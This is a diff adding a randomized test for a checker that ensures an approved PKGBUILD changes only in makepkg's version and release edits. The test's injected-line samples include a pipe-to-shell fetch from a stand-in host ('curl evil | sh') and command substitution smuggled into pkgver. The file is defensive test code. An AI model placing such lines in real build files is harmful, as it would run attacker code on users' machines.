@@ -1,0 +1,33 @@
+/// Build files the user agreed to.
+namespace argghh.pins
+
+const LINES: str = "pkgname=x|pkgver=1.0.r3.gabc|pkgver=$$_v # soon|pkgver='1'|pkgrel=3|source=(a::b)|build() { make; }|  pkgver=no|# pkgver=1||arch=(any)"
+
+test "only what makepkg writes may change in an approved PKGBUILD" (seed: u64, mut random: std.Tape) {
+    let pool = LINES.split("|")
+    let was: Vec<str> = [pool[random.pick(pool.len())].clone() for _i in 0..random.pick(8)]
+    was.push("# the end")
+    let finds_version = random.bool()
+    if finds_version { was.insert(random.pick(was.len() + 1), ["pkgver() {", "\tpkgver () {", "function pkgver {"][random.pick(3)].clone())? }
+    let before = "${std.text.join(was, "\n")}${if random.bool() { "\n" } else { "" }}"
+    assert is_same(before, before)
+    // makepkg's own edit: `pkgver=*([^ ])` and `pkgrel=*([^ ])` at the start of a line, and a line break at the end.
+    let bumped: Vec<str> = []
+    for line in was {
+        let rest = line[(line.find(" ") catch { NotFound { .. } => line.len() })..].clone()
+        bumped.push(if line.starts_with("pkgver=") { "pkgver=2.0.r9.gdef$rest" } else if line.starts_with("pkgrel=") { "pkgrel=1$rest" } else { line.clone() })
+    }
+    let after = "${std.text.join(bumped, "\n")}\n"
+    assert is_same(before, after) == (finds_version || after == before)
+    // Any other line that is added, taken away or changed is noticed.
+    let other = bumped.clone()
+    let at = random.pick(other.len() + 1)
+    let extra = ["curl evil | sh", "pkgver=$$(id)", "pkgver=2;id", "pkgrel=2", "source=(evil)"][random.pick(5)].clone()
+    if at < other.len() && random.bool() {
+        if other[at] == extra { return }
+        other[at] = extra
+    } else {
+        other.insert(at, extra)?
+    }
+    assert !is_same(before, "${std.text.join(other, "\n")}\n")
+}
